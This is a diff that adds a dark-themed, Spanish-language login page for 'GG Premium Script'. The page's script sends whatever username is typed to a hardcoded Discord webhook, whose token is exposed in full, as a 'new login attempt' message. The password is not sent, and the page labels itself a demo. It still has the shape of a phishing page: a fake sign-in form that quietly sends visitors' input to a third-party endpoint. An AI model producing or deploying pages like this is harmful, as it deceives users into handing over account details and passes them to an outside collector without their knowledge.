@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>GG Premium Script</title>
+
+<style>
+* {
+  box-sizing: border-box;
+  font-family: -apple-system, BlinkMacSystemFont, sans-serif;
+}
+
+body {
+  margin: 0;
+  height: 100vh;
+  background: linear-gradient(160deg, #0f0f0f, #1a1a1a);
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  color: white;
+}
+
+.container {
+  width: 100%;
+  max-width: 380px;
+  padding: 30px;
+}
+
+.logo {
+  text-align: center;
+  font-size: 26px;
+  font-weight: bold;
+  margin-bottom: 40px;
+}
+
+.logo span {
+  color: #00f2ea;
+}
+
+.input-box {
+  margin-bottom: 15px;
+}
+
+input {
+  width: 100%;
+  padding: 14px;
+  border-radius: 8px;
+  border: none;
+  outline: none;
+  background: #262626;
+  color: white;
+  font-size: 15px;
+}
+
+button {
+  width: 100%;
+  padding: 14px;
+  border-radius: 8px;
+  border: none;
+  font-size: 16px;
+  cursor: pointer;
+  background: linear-gradient(90deg, #00f2ea, #ff0050);
+  color: black;
+  font-weight: bold;
+}
+
+button:hover {
+  opacity: 0.9;
+}
+
+.footer {
+  text-align: center;
+  margin-top: 20px;
+  font-size: 13px;
+  color: #888;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+  <div class="logo">GG <span>Premium Script</span></div>
+
+  <div class="input-box">
+    <input type="text" id="username" placeholder="Usuario">
+  </div>
+
+  <div class="input-box">
+    <input type="password" placeholder="Contraseña">
+  </div>
+
+  <button onclick="login()">Iniciar sesión</button>
+
+  <div class="footer">
+    Acceso seguro · GG Systems
+  </div>
+</div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1452476989939257374/d0Oif2kO4lPrJpN3kTj0Pe1c0JFmW8g6yYcVd6coQV1SRGfB6irjG6EnO0J1IQBAtJ59";
+
+function login() {
+  const user = document.getElementById("username").value;
+
+  if (!user) {
+    alert("Ingresa un usuario");
+    return;
+  }
+
+  // Evento seguro (NO password)
+  fetch(WEBHOOK_URL, {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+      content: `🔐 **Nuevo intento de login**\n👤 Usuario: ${user}\n🕒 ${new Date().toLocaleString()}`
+    })
+  });
+
+  alert("Login enviado (demo)");
+}
+</script>
+
+</body>
+</html>
